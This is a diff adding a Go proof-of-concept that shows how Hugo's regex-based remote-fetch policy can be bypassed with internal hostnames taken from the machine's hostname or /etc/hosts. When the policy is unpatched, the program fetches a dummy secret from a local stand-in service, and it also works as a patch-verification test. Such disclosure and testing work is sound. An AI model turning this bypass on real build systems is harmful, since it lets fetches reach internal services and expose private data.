@@ -1,0 +1,201 @@
+// Proof-of-concept for a Server-Side Request Forgery / access-control defect
+// in Hugo's default remote-fetch security policy (security.http.urls).
+//
+// Hugo's default policy is meant to refuse builds that fetch from the build
+// machine itself or from hosts on its private network. It enforces this with
+// purely *textual* regular expressions over the URL string:
+//
+//	(?i)^https?://[a-z0-9]      // allow a normal "https://example.com" shape
+//	! ^https?://\d+\.           // deny dotted numeric IP literals
+//	! (?i)localhost             // deny the literal name "localhost"
+//	! (?i)^https?://[^/?#]*@    // deny userinfo (user@host)
+//
+// These textual rules cannot see where a host name actually points. A host
+// name that is NOT written as a plain dotted address — e.g. the build
+// machine's own hostname, or any internal name — sails past every deny rule
+// yet resolves to a loopback or private-network address. The build will then
+// happily connect to that internal address, which the default policy was
+// supposed to forbid.
+//
+// This program drives the real security check,
+// security.Config.CheckAllowedHTTPURL, exactly as resources.GetRemote does.
+// It picks a host name that (a) the textual rules accept and (b) resolves to a
+// loopback/private address, stands up a local HTTP server on that very address
+// to stand in for an internal service, and asks the policy whether the fetch
+// is allowed.
+//
+//   - Unpatched source: the policy ALLOWS the URL. The program then proves the
+//     point by actually fetching the "internal" secret through that URL and
+//     exits non-zero.
+//   - Patched source: the policy REFUSES the URL with the package's
+//     access-denied error (carrying the original URL), and the program exits 0.
+//
+// Run from inside the Hugo module tree, e.g.:
+//
+//	go run /output/poc.bin
+package main
+
+import (
+	"context"
+	"fmt"
+	"io"
+	"net"
+	"net/http"
+	"net/url"
+	"os"
+	"strings"
+	"time"
+
+	"github.com/gohugoio/hugo/config"
+	"github.com/gohugoio/hugo/config/security"
+)
+
+func fail(format string, args ...any) {
+	fmt.Fprintf(os.Stderr, "poc: "+format+"\n", args...)
+	os.Exit(2)
+}
+
+// isLocalOrPrivate mirrors the set of addresses the default policy is meant to
+// refuse: the local machine and private/internal networks.
+func isLocalOrPrivate(ip net.IP) bool {
+	return ip.IsLoopback() ||
+		ip.IsPrivate() ||
+		ip.IsLinkLocalUnicast() ||
+		ip.IsLinkLocalMulticast() ||
+		ip.IsInterfaceLocalMulticast() ||
+		ip.IsUnspecified()
+}
+
+// pickInternalHost returns a host name that the default textual policy accepts
+// but that resolves to a loopback/private address, together with one such
+// resolved address. The build machine's own hostname is exactly such a name in
+// a typical container/CI environment (it is mapped to a private address in
+// /etc/hosts), and it is written as a name rather than a dotted quad, so the
+// textual deny rules do not catch it.
+func pickInternalHost(pc security.Config) (host string, addr net.IP) {
+	var candidates []string
+	if h, err := os.Hostname(); err == nil && h != "" {
+		candidates = append(candidates, h)
+	}
+	// Any additional non-"localhost" names from /etc/hosts are good candidates
+	// too: they are internal names that resolve to local/private addresses.
+	if b, err := os.ReadFile("/etc/hosts"); err == nil {
+		for _, line := range strings.Split(string(b), "\n") {
+			if i := strings.IndexByte(line, '#'); i >= 0 {
+				line = line[:i]
+			}
+			fields := strings.Fields(line)
+			for _, name := range fields[min(1, len(fields)):] {
+				if !strings.EqualFold(name, "localhost") &&
+					!strings.Contains(name, ":") {
+					candidates = append(candidates, name)
+				}
+			}
+		}
+	}
+
+	resolver := net.DefaultResolver
+	for _, name := range candidates {
+		// Must be accepted by the (textual) default policy to begin with,
+		// otherwise it is already refused and proves nothing.
+		if pc.CheckAllowedHTTPURL("http://"+name+"/") != nil &&
+			!security.IsAccessDenied(pc.CheckAllowedHTTPURL("http://"+name+"/")) {
+			continue
+		}
+		ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
+		addrs, err := resolver.LookupIPAddr(ctx, name)
+		cancel()
+		if err != nil {
+			continue
+		}
+		for _, a := range addrs {
+			if isLocalOrPrivate(a.IP) {
+				return name, a.IP
+			}
+		}
+	}
+	return "", nil
+}
+
+func min(a, b int) int {
+	if a < b {
+		return a
+	}
+	return b
+}
+
+func main() {
+	// Build the default security configuration: no [security] overrides, so
+	// the built-in hardened default policy is in force.
+	pc, err := security.DecodeConfig(config.New())
+	if err != nil {
+		fail("failed to decode default security config: %v", err)
+	}
+
+	host, addr := pickInternalHost(pc)
+	if host == "" {
+		fail("environment has no host name that resolves to a local/private address; cannot demonstrate the defect")
+	}
+
+	// Stand up a local HTTP server bound to the resolved internal address to
+	// play the role of a service on the build machine / private network.
+	ln, err := net.Listen("tcp", net.JoinHostPort(addr.String(), "0"))
+	if err != nil {
+		// Fall back to binding the loopback/all-interfaces if the specific
+		// address cannot be bound; the policy decision does not depend on it.
+		ln, err = net.Listen("tcp", net.JoinHostPort("127.0.0.1", "0"))
+		if err != nil {
+			fail("failed to start stand-in internal server: %v", err)
+		}
+	}
+	defer ln.Close()
+
+	const secret = "INTERNAL-SECRET-DATA"
+	srv := &http.Server{
+		Handler: http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+			io.WriteString(w, secret)
+		}),
+	}
+	go srv.Serve(ln)
+	defer srv.Close()
+
+	_, port, _ := net.SplitHostPort(ln.Addr().String())
+
+	// The attacker-controlled input: a URL whose host is an internal name
+	// (NOT a plain dotted address) that resolves to a local/private address.
+	target := (&url.URL{Scheme: "http", Host: net.JoinHostPort(host, port), Path: "/"}).String()
+
+	fmt.Printf("poc: default policy in force\n")
+	fmt.Printf("poc: internal host %q resolves to %s (local/private)\n", host, addr)
+	fmt.Printf("poc: asking security policy about %q\n", target)
+
+	checkErr := pc.CheckAllowedHTTPURL(target)
+
+	if checkErr == nil {
+		// DEFECT: the default policy allowed a fetch to a local/private host.
+		// Demonstrate concretely that the build can reach the internal service.
+		fmt.Printf("poc: VULNERABLE - policy allowed the internal URL\n")
+		resp, ferr := http.Get(target)
+		if ferr == nil {
+			body, _ := io.ReadAll(resp.Body)
+			resp.Body.Close()
+			fmt.Printf("poc: fetched internal data via the allowed URL: %q\n", strings.TrimSpace(string(body)))
+		}
+		os.Exit(1)
+	}
+
+	// Patched: the fetch must be refused via the package's access-denied error,
+	// and the error must carry the original URL as its name.
+	if !security.IsAccessDenied(checkErr) {
+		fail("URL was refused, but not via the package's access-denied error: %v", checkErr)
+	}
+	if !strings.Contains(checkErr.Error(), target) {
+		fail("access-denied error does not reference the original URL %q: %v", target, checkErr)
+	}
+	if !strings.Contains(checkErr.Error(), "security.http.urls") {
+		fail("access-denied error does not reference the security.http.urls policy: %v", checkErr)
+	}
+
+	fmt.Printf("poc: FIXED - policy refused the internal URL via access-denied error\n")
+	os.Exit(0)
+}
